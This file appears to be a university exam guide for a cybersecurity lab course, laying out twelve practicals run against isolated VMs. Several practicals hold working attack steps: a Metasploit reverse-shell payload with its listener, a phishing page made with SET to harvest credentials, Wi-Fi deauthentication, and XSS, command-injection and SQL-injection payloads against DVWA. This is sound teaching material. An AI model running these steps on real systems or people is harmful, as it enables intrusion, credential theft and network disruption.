@@ -1,0 +1,501 @@
+CYBER SECURITY AND RISK ASSESSMENT - PRACTICAL EXAM STEPS
+Course Code: PSCS604 | 12 Practicals
+================================================================
+
+IMPORTANT NOTE BEFORE YOU START
+--------------------------------
+All these practicals must be performed ONLY on your own lab machines
+(Kali Linux VM, Metasploitable2 VM, DVWA, XAMPP) inside an isolated
+lab network. Never point these tools at a real website, a real
+person's Wi-Fi, or any system you do not own or have written
+permission to test. Running these tools against systems you don't
+own is illegal.
+
+Typical lab setup needed:
+- Kali Linux (VM in VirtualBox/VMware) - attacker machine
+- Metasploitable2 (VM) - vulnerable target machine
+- A Windows VM - victim machine for Metasploit practical
+- XAMPP + DVWA - vulnerable web app for SQLi/XSS practicals
+- All VMs on the same "Host-only" or "Internal" virtual network
+  (e.g. 192.168.2.0/24) so they can reach each other but not the
+  real internet/other students' machines.
+
+================================================================
+PRACTICAL 1: Build a Penetration Testing Verification Lab (Kali Linux)
+================================================================
+Aim: Explore and build a verification lab for penetration testing.
+Tools: Kali Linux (VM), VirtualBox/VMware, terminal.
+
+Steps:
+1. Install VirtualBox or VMware on your host machine.
+2. Download the Kali Linux VM image and import it into VirtualBox/VMware.
+3. Start the Kali Linux VM and open a Terminal.
+4. Check your network configuration:
+   ip a
+5. Note your Kali machine's IP address (e.g. 192.168.2.51) from the
+   output under eth0/inet.
+6. Run a basic network scan on your own subnet to confirm the lab
+   network is reachable:
+   sudo nmap -sP 192.168.2.51/24
+7. Confirm the scan reports hosts that are "up" on your lab network.
+
+Output: ip a shows your interfaces and IP; nmap -sP lists live hosts
+on your lab subnet (e.g. the gateway 192.168.2.1 is up).
+
+Conclusion: A working, isolated Kali Linux lab is ready, with its own
+IP on a private lab network, ready for the remaining practicals.
+
+================================================================
+PRACTICAL 2: OSINT and Passive Reconnaissance
+================================================================
+Aim: Use of open-source intelligence (OSINT) and passive reconnaissance.
+Tools: Kali Linux terminal - whois, dig, whatweb, nslookup, wafw00f,
+theHarvester, ifconfig, netstat, ping, traceroute.
+
+Steps:
+1. Open Kali terminal.
+2. Run whois on a domain to get registrar/owner info:
+   whois <domain-name>
+3. Run dig to query DNS records:
+   dig <domain-name>
+4. Run whatweb to fingerprint web technologies of a site:
+   whatweb <domain-name>
+5. Run nslookup interactively to look up records:
+   nslookup
+   > <domain-name>
+   > set type=NS
+   > <domain-name>
+   > set type=MX
+   > <domain-name>
+6. Run wafw00f to detect if a firewall (WAF) is present:
+   wafw00f <domain-name>
+7. Run theHarvester to gather emails/subdomains/hosts:
+   theHarvester -d <domain-name> -b bing,yahoo
+8. Run ifconfig to view your own network interfaces:
+   ifconfig
+9. Run netstat to view active TCP/IP connections:
+   netstat -ano
+10. Run ping to check connectivity to a host:
+    ping <target-ip-or-domain>
+11. Run traceroute to see the path packets take:
+    traceroute <domain-name>
+
+Output: Each command returns domain/DNS/technology/connection info
+(registrar details, name servers, mail servers, WAF name, emails
+found, interface IP, active connections, ping replies, hop list).
+
+Conclusion: Passive/OSINT recon gathered public information about a
+target without touching it directly, which is the first phase of any
+security assessment.
+
+================================================================
+PRACTICAL 3: Enumerating Host, Port and Service Scanning
+================================================================
+Aim: Enumerate hosts, ports and services on a target network using
+Nmap and analyse results to identify exposed services.
+Tools: Kali Linux, Nmap, target VM Metasploitable2 (lab network
+e.g. 192.168.2.0/24).
+
+Steps:
+1. Host discovery (ping sweep) across the lab subnet:
+   nmap -sn 192.168.2.0/24
+2. TCP SYN ("half-open") scan of the target:
+   sudo nmap -sS 192.168.2.52
+3. Full TCP port scan (all 65535 ports):
+   nmap -p- 192.168.2.52
+4. Service and version detection:
+   nmap -sV 192.168.2.52
+5. OS fingerprinting:
+   sudo nmap -O 192.168.2.52
+6. Aggressive scan and save a report to file:
+   sudo nmap -A -oN practical3_scan.txt 192.168.2.52
+
+Output: List of live hosts; list of open ports (e.g. 21, 22, 80);
+service names and versions (e.g. vsftpd 2.3.4 on port 21, OpenSSH on
+22, Apache httpd on 80); guessed OS; a saved text report.
+
+Conclusion: Enumeration revealed which hosts are alive, which ports
+and services are exposed, and their versions - the information needed
+before vulnerability scanning (Practical 4).
+
+================================================================
+PRACTICAL 4: Vulnerability Scanning and Assessment
+================================================================
+Aim: Perform vulnerability scanning and assessment.
+Tools: Nmap (vulners/vulscan/vuln NSE scripts), OWASP ZAP, Nikto,
+target Metasploitable2.
+
+A) Vulnerability scanning using Nmap
+1. Go to the Nmap scripts folder and list the scripts:
+   cd /usr/share/nmap/scripts
+   ls | wc -l
+2. Update the Nmap script database:
+   sudo nmap --script-updatedb
+3. Run Nmap with default scripts against the target:
+   sudo nmap -sC 192.168.2.51
+4. Find available scripts for SSH:
+   ls | grep ssh
+5. Get more info on a specific script:
+   nmap --script-help ssh2-enum-algos
+6. Run that script against the target:
+   nmap --script=ssh-run 192.168.2.51
+7. Find available scripts for HTTP:
+   ls | grep http
+
+B) Web server vulnerability scanning
+1. Start the Metasploitable2 website in Firefox on Kali (browse to
+   its IP address).
+2. Use Nikto to scan the target for vulnerabilities:
+   nikto -h 192.168.2.51 -p 80
+3. Browse to <targetIP>/phpinfo.php to see the PHP version and
+   configuration details.
+
+C) Customizing Nikto
+1. List all Nikto plugins:
+   nikto -list-plugins | more
+2. Run Nikto with a specific plugin and save an XML report:
+   sudo nikto -h 192.168.2.51 -p 80 -Plugins
+     "apacheusers(enumerate,dictionary:users.txt);report.xml" -output
+     apacheusers.xml
+3. View the saved report:
+   cat apacheusers.xml
+
+D) OWASP ZAP
+1. Install ZAP if not already present:
+   sudo apt install zaproxy
+2. Launch ZAP from the applications menu or type "zap".
+3. On start-up, choose to persist the session and update plugins from
+   the Marketplace tab.
+4. Enter the target URL to attack (your lab demo site) in "URL to
+   attack" and click Attack (or use the AJAX Spider first, then
+   Tools -> Active Scan, selecting a starting point).
+5. After the scan, click on the Alerts tab and drill down into each
+   finding (e.g. reflected XSS, missing security headers, information
+   disclosure).
+
+Output: List of NSE vulnerability scripts and their results; Nikto
+report listing outdated software/dangerous files; PHP info page;
+ZAP alerts list with risk levels.
+
+Conclusion: Vulnerability scanning combined Nmap NSE scripts, Nikto
+and OWASP ZAP to identify exposed services, outdated software and web
+application weaknesses on the target lab machine.
+
+================================================================
+PRACTICAL 5: Social Engineering Toolkit (SET)
+================================================================
+Aim: Use the Social Engineering Toolkit (SET) to demonstrate a
+credential-harvesting awareness exercise.
+Tools: Kali Linux, setoolkit.
+
+Steps:
+1. Install SET if needed:
+   sudo apt-get install setoolkit
+2. Launch it:
+   setoolkit
+3. From the main menu choose option 1) Social-Engineering Attacks.
+4. From the next menu choose option 2) Website Attack Vectors.
+5. From the next menu choose option 3) Credential Harvester Attack
+   Method.
+6. From the next menu choose option 1) Web Templates (or 2) Site
+   Cloner for a custom site).
+7. Enter your Kali machine's own IP address for the POST-back
+   (e.g. 192.168.2.50) when asked.
+8. Choose a template, e.g. 2) Google.
+9. On a second machine on the same lab network, open a browser and
+   type your Kali IP address (e.g. http://192.168.2.50).
+10. Enter test (dummy) credentials in the fake login page shown and
+    click Sign In.
+11. Go back to the Kali terminal: it will show "WE GOT A HIT!" along
+    with the captured POST parameters (the dummy email/password you
+    typed).
+12. Press Ctrl+C to generate a report when you are done.
+
+Output: SET captures the dummy username/email and password typed on
+the cloned login page and prints them in the terminal.
+
+Conclusion: SET demonstrated how easily an attacker can clone a login
+page and harvest credentials, highlighting why phishing awareness
+training and multi-factor authentication matter.
+
+================================================================
+PRACTICAL 6: Wireless and Bluetooth Attacks
+================================================================
+Aim: Explore reconnaissance techniques for wireless (Wi-Fi) and
+Bluetooth devices and understand common attack vectors.
+Tools: Kali Linux, aircrack-ng suite (airmon-ng, airodump-ng,
+aireplay-ng), bluetoothctl, hcitool, sdptool - run only against your
+own lab AP/devices.
+
+Part A - Wi-Fi reconnaissance
+1. List wireless interfaces:
+   iwconfig
+2. Put the adapter into monitor mode:
+   sudo airmon-ng start wlan0
+3. Survey nearby access points (your own lab AP):
+   sudo airodump-ng wlan0mon
+4. Capture a WPA handshake on your target AP (note its channel and
+   BSSID from step 3):
+   sudo airodump-ng -c 6 --bssid AA:BB:CC:DD:EE:FF -w capture wlan0mon
+5. In a second terminal, send deauth frames to force a handshake
+   (only against your own AP/clients):
+   sudo aireplay-ng --deauth 5 -a AA:BB:CC:DD:EE:FF wlan0mon
+
+Part B - Bluetooth reconnaissance
+6. Check the Bluetooth adapter:
+   hciconfig
+7. Start an interactive scan:
+   bluetoothctl
+   [bluetooth]# power on
+   [bluetooth]# scan on
+8. List nearby devices quickly:
+   hcitool scan
+9. Enumerate services/profiles on a discovered device:
+   sdptool browse AA:BB:CC:DD:EE:FF
+
+Output: List of nearby Wi-Fi APs with BSSID, channel, encryption
+type; a captured 4-way handshake file; list of nearby Bluetooth
+devices with MAC address and name; SDP service list for a device.
+
+Conclusion: Monitor-mode capture showed how exposed a Wi-Fi network
+is to offline analysis, and Bluetooth scanning showed how much device
+information is broadcast by default - recommend WPA2/WPA3 with
+strong passphrases and disabling Bluetooth discoverability.
+
+================================================================
+PRACTICAL 7: Exploiting Web-Based Applications (DVWA)
+================================================================
+Aim: Identify and test common web-application vulnerabilities
+(reflected XSS and command injection) on DVWA, and note mitigation.
+Tools: Kali Linux/XAMPP, DVWA, Firefox, Burp Suite/OWASP ZAP.
+
+Steps:
+1. Log in to DVWA (admin / password).
+2. Go to DVWA Security, set Security Level to Low, click Submit.
+3. Go to XSS (Reflected). In the Name field enter:
+   <script>alert('XSS')</script>
+   Submit it - a JavaScript alert box should pop up.
+4. Go to Command Injection. In the IP address field enter:
+   127.0.0.1 ; whoami
+   Submit it - the ping output plus the "whoami" result (server's
+   user account) should appear below.
+5. Configure Firefox to use a proxy (Burp Suite or OWASP ZAP) at
+   127.0.0.1:8080.
+6. Resubmit both forms above and inspect the raw HTTP
+   request/response in the proxy to see exactly which parameter
+   carried the malicious input.
+7. Repeat steps 3-4 at DVWA Security level Medium and High to see how
+   the application's fixes block the same payloads.
+
+Output: An alert box confirming XSS execution; whoami output proving
+the OS command ran; proxy log showing the raw vulnerable request.
+
+Conclusion: Unsanitised input let script injection (XSS) and shell
+command injection both succeed at Low security. Mitigation: encode
+output before rendering (prevents XSS) and validate/allow-list input
+instead of building shell commands from user input (prevents command
+injection).
+
+================================================================
+PRACTICAL 8: Metasploit Framework for Exploitation
+================================================================
+Aim: Use the Metasploit Framework for exploitation.
+Tools: Kali Linux, msfvenom, msfconsole, a Windows victim VM -
+isolated lab network only.
+
+Steps:
+1. Note both IPs: on Windows run ipconfig in cmd, on Kali run
+   ifconfig.
+2. On Kali, generate a reverse-shell payload:
+   sudo msfvenom -p windows/x64/meterpreter/reverse_tcp
+     LHOST=192.168.2.51 LPORT=4444 -f exe -o hacker.exe
+3. Confirm the file location:
+   pwd
+4. Start a simple web server in that folder to transfer the file:
+   python3 -m http.server 8000
+5. On the Windows VM, open a browser and go to:
+   http://192.168.2.51:8000
+   Click the folder shown, then download hacker.exe.
+6. Back on Kali, open msfconsole:
+   msfconsole
+7. Inside msfconsole, set up the listener:
+   use exploit/multi/handler
+   set payload windows/x64/meterpreter/reverse_tcp
+   set LPORT 4444
+   set LHOST 192.168.2.51
+   show options
+   exploit
+8. On the Windows VM, run the downloaded hacker.exe.
+9. Back on Kali, the Meterpreter session should open. Try:
+   shell
+   ipconfig
+   whoami
+   whoami /priv
+   exit
+   sysinfo
+
+Output: msfvenom creates hacker.exe; after it is executed on the
+Windows VM, msfconsole shows "Meterpreter session 1 opened", and
+shell/sysinfo/whoami commands return the victim's details.
+
+Conclusion: A reverse-TCP Meterpreter payload gave remote command
+execution and system information disclosure on the Windows victim
+machine, demonstrating a classic client-side exploitation chain.
+
+================================================================
+PRACTICAL 9: SQL Injection (Data-Driven Application)
+================================================================
+Aim: Inject code in a data-driven application - SQL Injection.
+Tools: XAMPP (Apache + MySQL), DVWA.
+
+Steps:
+1. Open XAMPP Control Panel, start Apache and MySQL.
+2. Copy the DVWA folder into C:\xampp\htdocs\ and rename the folder
+   "dvwa" if needed.
+3. Open config\config.inc.php, make sure $_DVWA['db_password'] is set
+   to an empty string ('') to match your local MySQL root account.
+4. Browse to:
+   http://localhost/dvwa/setup.php
+   Click "Create / Reset Database".
+5. Log in with username: admin, password: password.
+6. Go to the SQL Injection page. In the User ID box type:
+   1
+   Click Submit - a single user record is returned.
+7. Try:
+   a' or ''='
+   Click Submit - this returns ALL user records, bypassing the
+   intended single-ID filter (classic OR-based injection).
+8. Try:
+   1=1
+   Click Submit - again returns multiple/all records because the
+   condition is always true.
+9. Try:
+   1*
+   Click Submit and observe the output (tests how the app handles an
+   unexpected character).
+
+Output: Depending on the payload, the page returns one record (valid
+numeric ID), all records (OR-based injection payload), or an
+error/altered result - proving the input is concatenated directly
+into the SQL query without sanitisation.
+
+Conclusion: The application was vulnerable to classic SQL injection
+because user input was inserted directly into the SQL query.
+Mitigation: use parameterised queries/prepared statements, and
+validate/escape all user input server-side.
+
+================================================================
+PRACTICAL 10: Sniff Wi-Fi Hotspots in a Wireless Network
+================================================================
+Aim: Sniff Wi-Fi hotspots in a wireless network.
+Tools: Wireshark.
+
+Steps:
+1. Install and open Wireshark.
+2. In the Capture interface list, select your Wi-Fi interface and
+   click Start.
+3. Let it capture - the source, destination and protocol of each
+   packet on the Wi-Fi will be displayed live.
+4. In a browser, open a lab/test login page (e.g. a local test site)
+   and enter a dummy username and password, then submit.
+5. Stop the Wireshark capture.
+6. In the filter bar, type:
+   http
+   and press Enter to show only HTTP traffic.
+7. Look in the "Info" column for a line with "POST" - this is the
+   login form submission.
+8. Click that packet, expand "HTML Form URL Encoded" in the packet
+   details pane at the bottom to reveal the submitted
+   username/password in plain text (since HTTP is unencrypted).
+
+Output: Wireshark packet list showing source/destination/protocol;
+filtered HTTP POST packet revealing the plaintext
+username/password that was submitted.
+
+Conclusion: Login credentials sent over plain HTTP (not HTTPS) can be
+read directly from captured packets, proving why login forms must
+always use HTTPS/TLS encryption.
+
+================================================================
+PRACTICAL 11: Analyse Strength of a Wi-Fi Network
+================================================================
+Aim: Analyse the strength of a Wi-Fi network.
+Tools: Windows Command Prompt (netsh wlan).
+
+Steps:
+1. Open Command Prompt as Administrator.
+2. Run:
+   netsh wlan show interfaces
+3. Note the fields in the output: SSID, BSSID, Authentication
+   (e.g. WPA2-Personal), Cipher (e.g. CCMP), Channel, Receive rate,
+   Transmit rate, and Signal (percentage).
+4. Optionally also run:
+   netsh wlan show networks mode=bssid
+   to see all nearby networks with their signal strength and security
+   type.
+
+Output: Interface details including Authentication type, Cipher,
+Channel, Receive/Transmit rate in Mbps, and Signal strength as a
+percentage (e.g. Signal: 100%).
+
+Conclusion: netsh wlan show interfaces reports both the security
+configuration (authentication/cipher) and the live signal quality of
+the currently connected Wi-Fi network, useful for diagnosing weak
+signal or weak encryption.
+
+================================================================
+PRACTICAL 12: Discover Wireless Access Points in a Wireless Network
+================================================================
+Aim: Discover wireless access points in a wireless network.
+Tools: Kali Linux, iwconfig, airmon-ng, airodump-ng, aireplay-ng.
+
+Steps:
+1. If using a USB Wi-Fi adapter with a Kali VM, make sure it is
+   attached to the VM (not the host OS) via the USB icon.
+2. List wireless interfaces:
+   iwconfig
+3. (Optional) Increase adapter transmit power:
+   iwconfig wlan0 txpower 30
+4. Put the interface into monitor mode:
+   airmon-ng start wlan0
+   (this creates a monitor interface such as wlan0mon or mon0)
+5. Kill interfering processes that can disrupt monitor mode:
+   airmon-ng check kill
+6. View the local wireless environment and list all nearby access
+   points:
+   airodump-ng wlan0mon
+   Note the BSSID, PWR (signal power), CH (channel), ENC (encryption:
+   OPN/WEP/WPA/WPA2), and ESSID (network name) for each AP shown.
+7. Confirm the wireless adapter can inject packets (required for
+   later attacks):
+   aireplay-ng -9 wlan0mon
+
+Output: A table of nearby BSSIDs with signal power, channel,
+encryption type and network name; confirmation message "Injection is
+working!" from the packet-injection test.
+
+Conclusion: airodump-ng successfully discovered all wireless access
+points within range of the lab adapter, along with their security
+configuration, and confirmed the adapter is capable of packet
+injection for further authorised wireless testing.
+
+================================================================
+GENERAL EXAM TIPS
+================================================================
+- Open a terminal and run "ip a" or "ifconfig" first in every
+  practical to confirm your Kali IP, since many commands need it.
+- Always use "sudo" before commands that touch network interfaces or
+  raw sockets (nmap -sS, -O, airmon-ng, aireplay-ng, etc.).
+- Keep Kali, Metasploitable2 and the Windows VM on the SAME lab
+  network (Host-only/Internal adapter), not NAT, so they can see each
+  other.
+- For Practicals 6 and 12 (Wi-Fi monitor mode), a physical/USB Wi-Fi
+  adapter supporting monitor mode is usually required - a built-in
+  laptop Wi-Fi card inside a VM often cannot do this. Confirm with
+  your lab instructor what hardware is available on exam day.
+- For every practical, write in your journal: Aim, Tools/Software,
+  Steps (numbered, with exact commands), Output (screenshot or typed
+  result), and a short Conclusion - this is the format examiners
+  expect.
+- Take a screenshot after each command before moving to the next
+  step, so you have proof of execution for your file.
